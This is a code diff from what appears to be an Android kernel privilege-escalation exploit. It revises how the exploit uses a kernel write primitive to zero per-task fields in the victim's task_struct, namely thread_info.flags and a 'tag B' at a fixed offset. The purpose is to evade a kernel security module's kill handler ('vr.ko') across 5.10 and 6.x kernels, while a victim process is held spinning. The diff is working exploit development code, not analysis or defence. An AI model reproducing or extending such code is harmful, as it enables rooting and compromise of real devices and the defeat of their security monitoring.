@@ -2606,16 +2606,16 @@ namespace ghostlock::session::backend {
          * B at task+0x2c (padding). The 5.10 generation has neither.
          *
          * The UI choice is authoritative: Auto clears only when the probe finds
-         * a vr module AND the profile is 6.x, On forces the write (the 5.x
-         * direction is warned about and logged), Off never writes.
+         * a vr module AND the profile is 6.x, On forces the flags clear (tag B
+         * still only on 6.x), Off never writes.
          *
-         * This exploit primitive is 64-bit granular, so the clear is one
-         * 8-byte zero store at task+0x00 (thread_info.flags): it clears tag A
-         * and the syscall-tracepoint bit that gates the module's sys_exit kill
-         * handler. Tag B is deliberately left untouched: the aligned window
-         * covering it starts at task+0x28, which is thread_info.cpu on 6.x and
-         * thread_info.scs_sp on 5.10 (CONFIG_SHADOW_CALL_STACK=y); zeroing it
-         * clobbers a live field. See src/core/vrko/vrko_tag.h.
+         * The clear writes two 8-byte zero stores on 6.x: task+0x00
+         * (thread_info.flags — tag A and the syscall-tracepoint bit) and
+         * task+0x2c (tag B + thread_info tail padding + __state, avoiding
+         * thread_info.cpu at +0x28). The tag-B store requires __state ==
+         * TASK_RUNNING (0), so it runs while the victim is held in its
+         * W2 userspace spin rather than sleeping in the pipe read.
+         * See src/core/vrko/vrko_tag.h.
          * ------------------------------------------------------------------ */
             support::run_state::enter("w2b");
             {
@@ -2635,11 +2635,10 @@ namespace ghostlock::session::backend {
                 }
 
                 /* The user's tri-state choice decides. The version and probe
-                 * only feed the recommendation Auto resolves to; On/Off is
-                 * final, including the 5.x scs_sp direction and a run with no
-                 * module detected. Both are warned about and logged. The
-                 * decision, its reason strings and the target addresses are the
-                 * shared policy in src/core/vrko/vrko_tag.c. */
+                 * only feed the recommendation Auto resolves to; On/Off are
+                 * final for the flags write. The decision, its reason strings
+                 * and the target addresses are the shared policy in
+                 * src/core/vrko/vrko_tag.c. */
                 const config::VrKoMode vr_mode =
                         config::runtime_config_snapshot().vrko_tag_clear;
                 const uint8_t vr_kernel_major = g_exploit_session.profile.kernel_major();
@@ -2653,19 +2652,19 @@ namespace ghostlock::session::backend {
                         vr_write_tags ? 1 : 0, static_cast<unsigned>(vr_kernel_major),
                         vr.present, vr_reason);
                 if (vr_write_tags && !vr_recommended) {
-                    pr_warning("vr.ko tag clear: user override forces the tag writes "
+                    pr_warning("vr.ko tag clear: user override forces the flags clear "
                                "(recommended=0 kernel_major=%u probe=%d)\n",
                                static_cast<unsigned>(vr_kernel_major), vr.present);
                 }
 
                 if (vr_write_tags) {
-                    /* One zero write: the flags word (tag A + tracepoint bit).
-                     * Tag B is deliberately left untouched (its aligned window
-                     * is thread_info.cpu/scs_sp). Fail closed: if the write did
-                     * not land, the task may still be tagged, so the victim is
-                     * retired here and W2 is never attempted on it. */
+                    /* Fail closed: if any planned write did not land, or the
+                     * victim could not be held spinning for tag B, the task
+                     * may still carry tag B (the (0,1) xor-kill state once
+                     * KernelSU marks it), so the victim is retired here and
+                     * W2 is never attempted on it. */
                     vrko_targets vr_targets{};
-                    vrko_plan(child_task, &vr_targets);
+                    vrko_plan(child_task, static_cast<int>(vr_kernel_major), &vr_targets);
                     auto vr_write_zero = [](void *ctx, unsigned long long addr,
                                             const char *what) -> int {
                         auto *target_session = static_cast<ExploitSession *>(ctx);
@@ -2676,8 +2675,20 @@ namespace ghostlock::session::backend {
                                ? 0
                                : -1;
                     };
-                    const int vr_clear_status =
-                            vrko_clear(&vr_targets, vr_write_zero, &session);
+                    int vr_clear_status;
+                    int vr_spin_held = 0;
+                    if (vr_targets.write_tagb) {
+                        vr_spin_held = victim::arm_w2_spin(&w2_context);
+                    }
+                    if (!vr_targets.write_tagb || vr_spin_held) {
+                        vr_clear_status =
+                                vrko_clear(&vr_targets, vr_write_zero, &session);
+                    } else {
+                        vr_clear_status = VRKO_CLEAR_TAGB_FAILED;
+                    }
+                    if (vr_spin_held) {
+                        victim::release_victim_spin(w2_context);
+                    }
 
                     if (vr_clear_status == VRKO_CLEAR_OK) {
                         pr_success("VR.ko per-task tags cleared\n");
